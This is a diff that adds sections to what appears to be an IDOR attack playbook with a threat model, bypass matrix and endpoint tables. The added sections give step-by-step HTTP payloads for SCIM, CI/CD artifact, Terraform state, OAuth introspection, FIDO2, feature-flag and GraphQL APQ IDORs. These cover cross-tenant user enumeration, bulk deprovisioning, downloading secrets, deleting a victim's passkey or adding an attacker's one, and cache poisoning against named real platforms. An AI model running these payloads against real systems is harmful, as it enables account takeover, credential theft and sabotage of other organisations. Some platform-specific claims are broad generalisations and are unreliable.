@@ -1128,7 +1128,7 @@ done
 
 ## Threat Model
 
-> Current patterns as of 2026-06-01. Update each session.
+> Current patterns as of 2026-06-04. Update each session.
 
 **What's being exploited in the wild:**
 
@@ -1288,6 +1288,57 @@ done
     CVE-2025-64706 (Typebot). Always check DELETE responses on token management endpoints for
     reflected credential values.
 
+26. **SCIM v2 provisioning endpoint IDOR** (NEW 2026-06) — Enterprise SCIM endpoints
+    (`/scim/v2/Users/{id}`, `/scim/v2/Groups/{id}`) authenticate via a single long-lived
+    SCIM token but perform no per-tenant isolation. Any SCIM token can enumerate, patch, or
+    deprovision users in any tenant on a shared endpoint. The SCIM Bulk endpoint amplifies
+    this to mass deprovisioning. Common in Okta, Azure AD, and Google Workspace integrations
+    that serve multiple organizations from the same SCIM server.
+
+27. **CI/CD pipeline artifact and secret IDOR** (NEW 2026-06) — Build artifact download APIs
+    (GitHub Actions `/repos/{org}/{repo}/actions/artifacts/{id}/zip`, GitLab CI
+    `/api/v4/projects/{id}/jobs/{id}/artifacts`) use numeric artifact/job IDs with token-level
+    auth but no project-level ownership check. Any valid platform token can download another
+    project's compiled artifacts, which regularly contain cached environment variables, test
+    DB dumps, and embedded secrets. Supply chain impact: cache poisoning via write IDOR
+    allows injecting malicious artifacts into another project's build pipeline.
+
+28. **Terraform remote state file IDOR** (NEW 2026-06) — Terraform Cloud workspace APIs expose
+    full state files at `/api/v2/workspaces/{id}/current-state-version`. User-level tokens
+    with org read access can fetch state files for every workspace in the org regardless of
+    explicit workspace membership. State files contain plaintext AWS credentials, DB passwords,
+    Kubernetes kubeconfigs, and Vault tokens. Self-hosted Terraform Enterprise uses sequential
+    integer workspace IDs enabling cross-org enumeration.
+
+29. **OAuth 2.0 token introspection IDOR** (NEW 2026-06) — RFC 7662 introspection endpoints
+    (`POST /oauth2/introspect`) intended for resource servers often accept any authenticated
+    session token as the caller credential instead of requiring matching `client_id`/`client_secret`.
+    This allows any authenticated user to introspect any other user's access or refresh token,
+    extracting `sub`, `email`, `scope`, `roles`, and `tenant_id` claims. Chains with token-leak
+    IDORs to produce a full session takeover pipeline.
+
+30. **FIDO2/WebAuthn credential management IDOR** (NEW 2026-06) — Passkey/FIDO2 credential
+    management APIs (`/api/users/{userId}/credentials/{credentialId}`) check authentication
+    but not ownership. Enables silent sabotage (delete victim's passkey → force SMS fallback
+    for SIM-swap ATO) or persistent access (register attacker's own authenticator to victim
+    account via write IDOR). Both operations survive password resets. Particularly dangerous
+    against accounts with hardware security keys as their only MFA factor.
+
+31. **Feature flag user-override API IDOR** (NEW 2026-06) — LaunchDarkly, Unleash, Split.io,
+    and similar platforms expose per-user flag override endpoints that accept any `userKey`
+    without ownership validation. Client-side SDK keys embedded in browser JS bundles are
+    frequently writable — enabling billing bypass (enable premium flag for self), feature
+    sabotage (disable security features for victims), or beta surface enumeration (list users
+    with security-only flags enabled to identify internal accounts).
+
+32. **GraphQL Automatic Persisted Queries (APQ) hash substitution IDOR** (NEW 2026-06) —
+    APQ caches GraphQL queries by SHA-256 hash. Privileged query hashes extracted from JS
+    bundles can be sent with low-privilege tokens — if the server executes the cached query
+    without re-evaluating the caller's authorization context, vertical escalation occurs.
+    Additionally, on servers that allow unauthenticated APQ registration, attackers can poison
+    the cache by mapping a malicious query to an expected hash, executing it when a privileged
+    client next sends that hash.
+
 ---
 
 ## Bypass Matrix
@@ -1335,6 +1386,13 @@ done
 | Path-based regex ACL | Inject URL-encoded slash `%2F..%2F`, Unicode solidus `／`, or null byte `%00` into ID field — ACL regex bypassed, router normalizes path |
 | Token deletion response | Send DELETE on another user's API token — response echoes plaintext credential value (CVE-2025-64706) |
 | OData resource authorization | Use `$expand` to traverse to related entities owned by other users; use `$filter` cross-tenant to enumerate records |
+| SCIM token validates auth but not tenant | Send `/scim/v2/Users?startIndex=1&count=100` with your SCIM token — returns users from all tenants if no org isolation |
+| CI/CD token scoped to org, not project | Download artifact zip for adjacent `run_id` / `job_id` from a different project's artifact endpoint |
+| Terraform user token with org-read | Fetch `/api/v2/workspaces/{id}/current-state-version` for any workspace ID — state file contains plaintext secrets |
+| OAuth token introspection resource-server check | Call `/oauth2/introspect` with your session bearer token instead of client credentials — server validates caller auth, not caller identity |
+| FIDO2 credential endpoint checks auth not ownership | DELETE `/api/users/{victim_id}/credentials/{cred_id}` — victim's passkey silently revoked; register your own authenticator via POST for persistent ATO |
+| Feature flag SDK key embedded in client JS | Override premium/security flags for any `userKey` via LaunchDarkly/Unleash write API using extracted client-side key |
+| GraphQL APQ server caches by hash | Submit privileged query hash from JS bundle with low-privilege token — server executes cached admin query under your session |
 
 ---
 
@@ -1382,6 +1440,13 @@ done
 | Token management endpoints (`DELETE /api/users/{id}/api-tokens/{id}`) | Integer / UUID | Delete victim's tokens + receive plaintext credential in response (CVE-2025-64706) |
 | Multi-auth-collection preferences/settings (platforms with multiple user types) | Sequential integer | Cross-collection ID collision: admin id=5 accesses customer id=5's data |
 | Any endpoint with `organizationId`/`workspaceId`/`tenantId` in request BODY (not URL) | UUID | Split-trust: URL param validated, body param unchecked → cross-org action |
+| SCIM v2 endpoints (`/scim/v2/Users`, `/scim/v2/Groups`) | UUID / Sequential integer | Cross-tenant user directory enumeration, deprovisioning; mass ATO precursor via directory enumeration |
+| CI/CD artifact download (`/actions/artifacts/{id}/zip`, `/jobs/{id}/artifacts`) | Numeric run/job ID | Another project's build secrets, env var exports, compiled binaries |
+| Terraform workspace state (`/api/v2/workspaces/{id}/current-state-version`) | UUID / Sequential integer | Plaintext AWS/GCP creds, DB passwords, K8s kubeconfigs in infrastructure state files |
+| OAuth introspection endpoint (`/oauth2/introspect`, `/token/info`) | Opaque bearer token | User identity claims (email, roles, tenant) without owning the account |
+| WebAuthn credential endpoints (`/api/users/{id}/credentials`, `/api/passkeys/{id}`) | Base64url / Numeric | Silently delete victim's passkey (force SMS fallback) or register attacker's authenticator → persistent ATO |
+| Feature flag override endpoints (`/api/v2/users/{key}/flags/{flag}`, `/api/admin/feature-overrides`) | String user key | Enable premium features for self (billing bypass) or disable security features for targets |
+| GraphQL APQ cache (`/graphql` with `persistedQuery` extension hash) | SHA-256 hash | Execute privileged admin queries using hash from JS bundle with low-privilege token |
 
 ---
 
@@ -2765,3 +2830,399 @@ GET /api/orders?filter[user_id][gte]=1&filter[user_id][lte]=9999
 # created_by, updated_by, tenant_id, org_id, company_id, account_id
 ```
 **Source:** https://owasp.org/www-project-top-ten/2021/A01_2021-Broken_Access_Control; https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Insecure%20Direct%20Object%20References
+
+---
+
+## SCIM v2 Provisioning Endpoint IDOR
+**Reference type:** UUID / Numeric (SCIM resource ID)
+**API pattern:** REST (SCIM v2 — RFC 7644)
+**Authorization flaw:** SCIM provisioning endpoints (`/scim/v2/Users/{id}`, `/scim/v2/Groups/{id}`) authenticate via a single long-lived SCIM bearer token issued per integration, not per user. Multi-tenant SCIM implementations that share an endpoint across organizations — common in Okta, Azure AD, and Google Workspace connectors — perform no tenant-scoping on resource ID lookups. Any SCIM token from Org A can enumerate Org B's users and groups if the token validation only checks authenticity, not the tenant the token belongs to. Additionally, the SCIM bulk endpoint (`POST /scim/v2/Bulk`) batches modifications that individually lack ownership checks.
+**Escalation:** Horizontal / Tenant isolation
+**Business impact:** Full enumeration of another organization's user directory, email addresses, group memberships, manager relationships, and department data. PATCH operations allow modifying or deprovisioning users in a foreign tenant. Critical in healthcare and finance SaaS where SCIM is the primary HR data feed.
+**Test payload:**
+```http
+# Step 1: Obtain your own SCIM bearer token from the integration settings.
+# Step 2: List your own users to confirm token works and observe ID format:
+GET /scim/v2/Users HTTP/1.1
+Host: target.com
+Authorization: Bearer <your-scim-token>
+→ {"totalResults": 45, "Resources": [{"id": "a1b2c3d4-...", "userName": "you@corp.com"}]}
+
+# Step 3: Enumerate via filter — cross-tenant search:
+GET /scim/v2/Users?filter=userName+eq+"victim@othercorp.com" HTTP/1.1
+Authorization: Bearer <your-scim-token>
+→ If returns victim's SCIM profile → cross-tenant IDOR confirmed
+
+# Step 4: Direct resource access by known ID:
+GET /scim/v2/Users/a1b2c3d4-e5f6-7890-abcd-ef1234567890 HTTP/1.1
+Authorization: Bearer <your-scim-token>
+→ Full user profile: email, phone, manager, department, roles, active status
+
+# Step 5: Enumerate sequential / UUID range:
+GET /scim/v2/Users?startIndex=1&count=100 HTTP/1.1
+Authorization: Bearer <your-scim-token>
+→ If no tenant isolation → all users across all tenants in pages of 100
+
+# Step 6: PATCH IDOR — disable a user in another tenant:
+PATCH /scim/v2/Users/VICTIM_USER_UUID HTTP/1.1
+Authorization: Bearer <your-scim-token>
+Content-Type: application/scim+json
+{"schemas":["urn:ietf:params:scim:api:messages:2.0:PatchOp"],
+ "Operations":[{"op":"replace","path":"active","value":false}]}
+→ If 200 OK → victim user deprovisioned (account locked) → denial-of-service / ATO precursor
+
+# Step 7: Bulk deprovisioning (highest impact):
+POST /scim/v2/Bulk HTTP/1.1
+Authorization: Bearer <your-scim-token>
+Content-Type: application/scim+json
+{"schemas":["urn:ietf:params:scim:api:messages:2.0:BulkRequest"],
+ "Operations":[
+   {"method":"DELETE","path":"/Users/VICTIM_USER_1"},
+   {"method":"DELETE","path":"/Users/VICTIM_USER_2"}
+ ]}
+
+# High-value endpoints beyond Users:
+GET /scim/v2/Groups               ← all groups, members
+GET /scim/v2/Roles                ← role assignments across tenants
+GET /scim/v2/EnterpriseUser       ← HR fields: salary band, cost center, hire date
+GET /scim/v2/ServiceProviderConfig ← reveals SCIM feature support of target
+```
+**Source:** https://datatracker.ietf.org/doc/html/rfc7644; https://owasp.org/www-project-api-security/
+
+---
+
+## CI/CD Pipeline Artifact and Secret IDOR
+**Reference type:** Numeric (run ID, job ID, build number)
+**API pattern:** REST (GitHub Actions, GitLab CI, Jenkins, CircleCI APIs)
+**Authorization flaw:** CI/CD platforms expose artifact download and pipeline variable APIs keyed by numeric run IDs or job IDs. Authorization validates that the caller has a platform token, but does not enforce that the artifact's originating repository or organization matches the token's scope. Sequential run IDs on shared platforms allow one project's token to download another project's build artifacts — including cached secrets, compiled binaries with embedded credentials, and test output containing database dumps.
+**Escalation:** Horizontal / Tenant isolation
+**Business impact:** Download another organization's compiled artifacts, environment variable exports, test reports, coverage reports, or cached build directories that contain embedded secrets. Write IDOR via artifact upload allows poisoning another project's cache — a supply chain attack vector. Highest impact in platforms where build caches are reused across PRs.
+**Test payload:**
+```http
+# === GitHub Actions ===
+# Step 1: List your own workflow runs to observe run_id format:
+GET /repos/YOUR_ORG/YOUR_REPO/actions/runs HTTP/1.1
+Authorization: Bearer <your-github-pat>
+→ {"workflow_runs": [{"id": 12345678, ...}]}
+
+# Step 2: List artifacts for an adjacent run_id:
+GET /repos/VICTIM_ORG/VICTIM_REPO/actions/runs/12345677/artifacts HTTP/1.1
+Authorization: Bearer <your-github-pat>
+→ If returns artifact list → IDOR confirmed (PAT scope mismatch)
+
+# Step 3: Download artifact zip (contains compiled output + any cached secrets):
+GET /repos/VICTIM_ORG/VICTIM_REPO/actions/artifacts/9876543/zip HTTP/1.1
+Authorization: Bearer <your-github-pat>
+→ Downloads artifact zip
+
+# GitHub: secrets are masked in logs, but env var exports to files are NOT:
+GET /repos/VICTIM_ORG/VICTIM_REPO/actions/runs/12345677/jobs HTTP/1.1
+→ Job log URL returned; download log for environment variable leaks
+
+# === GitLab CI ===
+# Step 1: List jobs (sequential job IDs):
+GET /api/v4/projects/TARGET_PROJECT_ID/jobs HTTP/1.1
+Authorization: Bearer <your-token>
+
+# Step 2: Download artifact by job ID:
+GET /api/v4/projects/TARGET_PROJECT_ID/jobs/VICTIM_JOB_ID/artifacts HTTP/1.1
+Authorization: Bearer <your-token>
+→ Downloads victim job's artifacts zip
+
+# Step 3: Access CI/CD variables (plaintext secrets):
+GET /api/v4/projects/TARGET_PROJECT_ID/variables HTTP/1.1
+Authorization: Bearer <your-token>
+→ {"key": "DATABASE_PASSWORD", "value": "prod_secret", "protected": false}
+
+# === Jenkins ===
+# Job artifacts at predictable path:
+GET /job/VICTIM_JOB_NAME/BUILD_NUMBER/artifact/secrets.env HTTP/1.1
+# → If anonymous read enabled or token scope not enforced → credentials file downloaded
+
+# === CircleCI ===
+GET /api/v2/project/github/VICTIM_ORG/VICTIM_REPO/pipeline HTTP/1.1
+Circle-Token: <your-token>
+# → Sequential pipeline IDs; cross-project access if token is org-scoped but not project-scoped
+```
+**Source:** https://owasp.org/www-project-top-ten/2021/A01_2021-Broken_Access_Control; https://github.com/swisskyrepo/PayloadsAllTheThings
+
+---
+
+## Terraform Remote State File IDOR
+**Reference type:** UUID / Numeric (workspace ID, run ID)
+**API pattern:** REST (Terraform Cloud / Terraform Enterprise API)
+**Authorization flaw:** Terraform remote state backends expose workspace state files via API. The Terraform Cloud API authenticates via user/team tokens but performs authorization checks at the organization level — not the workspace level. Any user token with read access to an organization can fetch the state file of every workspace in that organization, including workspaces they are not explicitly added to. In self-hosted Terraform Enterprise, workspace IDs may be sequential integers enabling cross-organization enumeration. State files contain **plaintext** database credentials, API keys, TLS certificates, SSH private keys, and cloud provider access keys embedded during infrastructure provisioning.
+**Escalation:** Horizontal / Tenant isolation
+**Business impact:** Complete exfiltration of all infrastructure secrets for any workspace in the organization. State files regularly contain AWS/GCP/Azure credentials, database passwords, Kubernetes kubeconfig files, and Vault tokens. A single successful state file download frequently leads to full cloud environment compromise.
+**Test payload:**
+```http
+# Terraform Cloud API base: https://app.terraform.io/api/v2/
+
+# Step 1: List all workspaces in your organization (observe workspace ID format):
+GET /api/v2/organizations/YOUR_ORG/workspaces HTTP/1.1
+Authorization: Bearer <your-user-token>
+→ {"data": [{"id": "ws-abc12345", "attributes": {"name": "production"}}]}
+
+# Step 2: Fetch the current state version for a workspace:
+GET /api/v2/workspaces/ws-abc12345/current-state-version HTTP/1.1
+Authorization: Bearer <your-user-token>
+→ {"data": {"attributes": {"hosted-state-download-url": "https://..."}}}
+
+# Step 3: Download the raw state file (contains all Terraform outputs + resource attrs):
+GET <hosted-state-download-url> HTTP/1.1
+Authorization: Bearer <your-user-token>
+→ Full JSON state file: sensitive_outputs, DB passwords, API keys in plaintext
+
+# Step 4: Enumerate other workspaces (substitute workspace ID):
+GET /api/v2/workspaces/ws-abc12346/current-state-version HTTP/1.1
+Authorization: Bearer <your-user-token>
+→ Another workspace's state if token lacks workspace-level scoping
+
+# Step 5: Access historical state versions (backup exfiltration):
+GET /api/v2/workspaces/ws-abc12345/state-versions HTTP/1.1
+Authorization: Bearer <your-user-token>
+→ List of all historical state versions with download URLs
+
+# Self-hosted Terraform Enterprise — sequential numeric workspace IDs:
+GET /api/v2/workspaces/1042/current-state-version HTTP/1.1
+Authorization: Bearer <your-user-token>
+→ Cross-organization state access if workspace IDs are global integers
+
+# Terraform state file typically contains:
+# - aws_access_key_id / aws_secret_access_key in resource attributes
+# - database_password, db_connection_string in outputs
+# - tls_private_key.pem_private_key in state
+# - kubernetes cluster credentials (base64 kubeconfig)
+# - vault_token, vault_auth_token
+
+# Detection: scan extracted state for patterns:
+jq '.resources[].instances[].attributes | to_entries[] | select(.value | type == "string" and length > 20)' terraform.tfstate
+```
+**Source:** https://developer.hashicorp.com/terraform/cloud-docs/api-docs; https://owasp.org/www-project-top-ten/2021/A01_2021-Broken_Access_Control
+
+---
+
+## OAuth 2.0 Token Introspection IDOR
+**Reference type:** Opaque bearer token string
+**API pattern:** REST (OAuth 2.0 introspection — RFC 7662)
+**Authorization flaw:** OAuth token introspection (`POST /oauth2/introspect`) is intended only for resource servers to validate tokens issued to them. Implementations that fail to bind introspection to the requesting client — either by skipping `client_id`/`client_secret` verification or by accepting any authenticated session token — allow any authorized party to introspect any other user's access or refresh token. This reveals the token's associated `sub`, `scope`, `exp`, active status, and any custom claims (roles, tenant, email) without possessing the token's target account credentials.
+**Escalation:** Horizontal / Vertical
+**Business impact:** Exfiltrate identity claims (email, roles, tenant memberships) from any active session token. Confirm whether a specific user's token is active (reconnaissance for targeted attacks). If the introspection response includes the token value or a re-issuable equivalent, escalates to full session takeover. Particularly impactful against tokens with elevated scopes (admin, write:all).
+**Test payload:**
+```http
+# Standard OAuth token introspection request (RFC 7662):
+POST /oauth2/introspect HTTP/1.1
+Host: auth.target.com
+Content-Type: application/x-www-form-urlencoded
+Authorization: Basic <base64(your_client_id:your_client_secret)>
+
+token=<victim_access_token_obtained_via_other_IDOR>
+
+→ {"active": true, "sub": "user_1002", "email": "victim@corp.com",
+    "scope": "read write admin", "exp": 1780000000, "roles": ["admin"]}
+
+# Bypass 1 — substitute session Bearer token for client credentials:
+POST /oauth2/introspect HTTP/1.1
+Authorization: Bearer <your-user-access-token>   ← user token, not client creds
+token=<target_token>
+→ If server validates caller is authenticated (not that caller == issuing client) → data returned
+
+# Bypass 2 — omit client authentication entirely:
+POST /oauth2/introspect HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+token=<target_token>
+→ Some implementations default to active=false for unknown tokens but still return claims
+
+# Bypass 3 — token_type_hint for refresh tokens (longer-lived, higher value):
+POST /oauth2/introspect HTTP/1.1
+Authorization: Bearer <your-token>
+token=<victim_refresh_token>&token_type_hint=refresh_token
+→ Returns refresh token claims including full scope set and expiry (weeks/months out)
+
+# Reconstitute victim identity from claims:
+# sub → user ID for IDOR enumeration
+# email → account identifier for password reset flow
+# scope → privilege escalation if admin scope present
+# tenant_id → organization UUID for multi-tenant IDOR
+
+# Obtain target tokens via:
+# - IDOR in /api/users/{id}/tokens → token list IDOR
+# - Error messages leaking tokens in stack traces
+# - Log injection IDOR (insert your log entry alongside victim's log)
+# - Access_token in URL (via referrer/history IDOR, server logs)
+```
+**Source:** https://datatracker.ietf.org/doc/html/rfc7662; https://portswigger.net/web-security/oauth
+
+---
+
+## FIDO2/WebAuthn Credential Management IDOR
+**Reference type:** Numeric / Base64url-encoded credential ID
+**API pattern:** REST
+**Authorization flaw:** WebAuthn/FIDO2 credential management APIs (`/api/users/{userId}/credentials/{credentialId}`) expose endpoints for listing, deleting, renaming, and revoking registered passkeys or hardware tokens. Authorization checks that the caller is authenticated but not that `{userId}` in the path or `credentialId` in the body belongs to the session. An attacker who obtains another user's `credentialId` (from a listing IDOR, email notification, or admin panel leak) can delete that passkey — locking the user out of passwordless login — or add their own credential to the victim's account for persistent access.
+**Escalation:** Horizontal
+**Business impact:** (1) Sabotage: delete a victim's only passkey → forces fallback to password/SMS, enabling social engineering. (2) Persistence: register attacker's own FIDO2 authenticator to victim's account → long-term silent ATO that survives password resets. (3) Reconnaissance: list credential IDs, authenticator names, and last-use timestamps to confirm which accounts use hardware keys vs. software passkeys.
+**Test payload:**
+```http
+# Step 1: List your own credentials and observe ID format:
+GET /api/users/1001/credentials HTTP/1.1
+Authorization: Bearer <your-token>
+→ {"credentials": [{"id": "AQIDBAUGBw...", "name": "YubiKey 5C", "createdAt": "..."}]}
+
+# Step 2: List another user's credentials (horizontal listing IDOR):
+GET /api/users/1002/credentials HTTP/1.1
+Authorization: Bearer <your-token>
+→ Returns victim's registered passkeys + metadata → confirms account uses FIDO2
+
+# Step 3: Delete another user's credential (blind sabotage):
+DELETE /api/users/1002/credentials/AQIDBAUGBw... HTTP/1.1
+Authorization: Bearer <your-token>
+→ 200 OK or 204 No Content → victim's passkey deleted; fallback auth now required
+
+# Step 4: Add attacker's credential to victim's account (write IDOR → persistent ATO):
+POST /api/users/1002/credentials HTTP/1.1
+Authorization: Bearer <your-token>
+Content-Type: application/json
+{
+  "attestation": "<attacker-webauthn-attestation-object>",
+  "clientDataJSON": "<attacker-clientDataJSON>",
+  "name": "Backup Key"
+}
+→ If 200 OK → attacker's authenticator added to victim's account
+
+# Step 5: Rename victim's credential (reconnaissance / notification suppression):
+PATCH /api/users/1002/credentials/AQIDBAUGBw... HTTP/1.1
+Authorization: Bearer <your-token>
+{"name": "Attacker Device"}
+
+# Common endpoint patterns:
+GET  /api/auth/webauthn/credentials?userId=1002
+DELETE /api/passkeys/{credentialId}
+POST /api/users/{userId}/2fa/fido2/register
+GET  /api/mfa/devices?user_id=1002
+DELETE /api/mfa/devices/{deviceId}
+
+# Credential ID formats:
+# - base64url string: AQIDBAUGBwgJCg...  (CBOR-encoded, 64-256 bytes)
+# - numeric: sequential integer (rare but present in older FIDO U2F implementations)
+# - UUID: some platforms assign UUID to the credential record, not the raw cred ID
+```
+**Source:** https://www.w3.org/TR/webauthn-2/; https://owasp.org/www-project-top-ten/2021/A01_2021-Broken_Access_Control
+
+---
+
+## Feature Flag User-Override API IDOR
+**Reference type:** Numeric / String (user key / user ID)
+**API pattern:** REST (LaunchDarkly, Unleash, Split.io, Flagsmith, GrowthBook APIs)
+**Authorization flaw:** Feature flag platforms expose per-user override APIs that allow forcing a specific flag value for a specific user ID regardless of rollout rules. These override endpoints authenticate via API key or admin session but do not validate that the `userKey` or `userId` in the request belongs to the authenticated caller's organization. Any API key holder (including leaked frontend SDK keys) can read, set, or clear overrides for any user ID across all tenants sharing the platform.
+**Escalation:** Horizontal / Vertical
+**Business impact:** (1) Enable/disable feature access for any user — turn on premium features for yourself (billing bypass) or disable security features for victims. (2) Target-specific beta unlock: enable unreleased features to enumerate new attack surface before public launch. (3) Sabotage: force `maintenance_mode=true` for specific user IDs, locking them out. (4) Read overrides: determine which users are in privileged A/B test groups (admin-only features, internal users, security researchers).
+**Test payload:**
+```http
+# === LaunchDarkly ===
+# List all feature flag overrides for any user key:
+GET /api/v2/projects/YOUR_PROJECT/environments/production/users/victim-user-id HTTP/1.1
+Authorization: Bearer <your-api-key>
+→ Returns all flag overrides set for victim-user-id
+
+# Set override: enable premium feature for your own account:
+PUT /api/v2/projects/YOUR_PROJECT/environments/production/users/YOUR_USER_ID/flags/premium-access HTTP/1.1
+Authorization: Bearer <your-api-key>
+Content-Type: application/json
+{"setting": true}
+
+# IDOR: enable for a different user key (no ownership check):
+PUT /api/v2/projects/YOUR_PROJECT/environments/production/users/VICTIM_USER_ID/flags/premium-access HTTP/1.1
+Authorization: Bearer <your-api-key>
+Content-Type: application/json
+{"setting": true}
+→ Victim gets premium access granted by attacker; billing bypassed
+
+# Enumerate users with specific flag overrides (admin reconnaissance):
+GET /api/v2/projects/PROJECT/environments/production/users?filter=flag:beta-security-dashboard HTTP/1.1
+Authorization: Bearer <your-api-key>
+→ Lists all users with beta dashboard override → identifies security team accounts
+
+# === Unleash ===
+# Toggle flag for specific user via context:
+POST /api/admin/projects/default/features/premium-feature/environments/production/variants HTTP/1.1
+Authorization: Bearer <your-unleash-api-key>
+Content-Type: application/json
+{"userId": "victim-user-id", "variant": "enabled"}
+
+# === Split.io ===
+GET https://api.split.io/internal/api/v2/splits/SPLIT_NAME/environments/ENVIRONMENT
+Authorization: Bearer <your-sdk-or-api-key>
+
+# Frontend SDK key leakage (common in browser JS):
+# LaunchDarkly client-side SDK keys are embedded in frontend JS bundles
+# They allow reading flag evaluations for any user context:
+# LDClient.variation('premium-access', {key: 'victim@corp.com'}, false)
+# → Returns current flag value for victim@corp.com context
+
+# Billing bypass chain:
+# 1. Find SDK key in page source (grep for /jsClientEnvironmentId/ or /clientSideId/)
+# 2. Call /api/v2/users/YOUR_KEY/flags/premium-feature with write endpoint
+# 3. Override premium flags for any user key
+```
+**Source:** https://docs.launchdarkly.com/api; https://owasp.org/www-project-top-ten/2021/A01_2021-Broken_Access_Control
+
+---
+
+## GraphQL Automatic Persisted Queries (APQ) Hash Substitution IDOR
+**Reference type:** SHA-256 hash string (APQ hash)
+**API pattern:** GraphQL
+**Authorization flaw:** Automatic Persisted Queries (APQ) cache GraphQL queries server-side by their SHA-256 hash. When a client sends only the hash, the server executes the cached query without re-validating authorization for that specific query text. An attacker who discovers a privileged query's SHA-256 hash (from JS bundle analysis or error messages) can execute it without possessing the query text. More critically, some implementations allow hash registration via the first-request flow without validating that the query being registered is safe — allowing IDOR through cache pollution with a malicious query mapped to an expected hash.
+**Escalation:** Horizontal / Vertical
+**Business impact:** Execute privileged admin queries without possessing the query text; bypass introspection-disabled environments where query discovery is blocked. If APQ allows unauthenticated hash registration, an attacker can register a malicious query (e.g., `query { users { id email role } }`) under an arbitrary hash and wait for a legitimate client with higher privilege to execute the same hash — the server runs the attacker's query in the legitimate context.
+**Test payload:**
+```http
+# Step 1: Standard APQ flow — send hash only (no query body):
+POST /graphql HTTP/1.1
+Content-Type: application/json
+Authorization: Bearer <your-token>
+{
+  "extensions": {
+    "persistedQuery": {"version": 1, "sha256Hash": "KNOWN_HASH"}
+  }
+}
+→ If server returns data → APQ hit; query executed without re-auth check
+
+# Step 2: Compute hash of a privileged query discovered in client JS bundle:
+python3 -c "
+import hashlib, json
+query = 'query AdminDashboard { allUsers { id email role isAdmin salary } }'
+h = hashlib.sha256(query.encode()).hexdigest()
+print(h)
+"
+→ e.g., a9b8c7d6e5f4...
+
+# Step 3: Send the hash with your non-admin token:
+POST /graphql HTTP/1.1
+Authorization: Bearer <low-privilege-token>
+{"extensions": {"persistedQuery": {"version": 1, "sha256Hash": "a9b8c7d6e5f4..."}}}
+→ If cached: runs AdminDashboard query in your session context
+→ If server uses cached query but applies your session's permissions → data filtered
+→ If server uses cached query AND cached authorization context → vertical escalation
+
+# Step 4: APQ cache poisoning — register malicious query under chosen hash:
+# First, confirm the server accepts new query registrations:
+POST /graphql HTTP/1.1
+{"query": "query MaliciousQuery { users { id email role } }",
+ "extensions": {"persistedQuery": {"version": 1, "sha256Hash": "<sha256 of the query>"}}}
+→ {"errors":[{"message":"PersistedQueryNotFound"}]} means server accepted the registration
+
+# Next request — server executes from cache:
+POST /graphql HTTP/1.1
+Authorization: Bearer <admin-or-service-account-token-obtained-separately>
+{"extensions": {"persistedQuery": {"version": 1, "sha256Hash": "<sha256 of the query>"}}}
+→ Returns full user list
+
+# Hash extraction from JS bundle:
+grep -oP '"sha256Hash"\s*:\s*"\K[a-f0-9]{64}' main.js
+grep -oP "persistedQuery.*?sha256Hash.*?'\K[a-f0-9]{64}" *.js
+
+# Common APQ-enabled frameworks: Apollo Server, GraphQL Yoga, Relay (client)
+# Indicator: "persistedQuery" key in request extensions
+# Test: send random hash → "PersistedQueryNotFound" = APQ enabled
+```
+**Source:** https://www.apollographql.com/docs/apollo-server/performance/apq/; https://portswigger.net/research/graphql
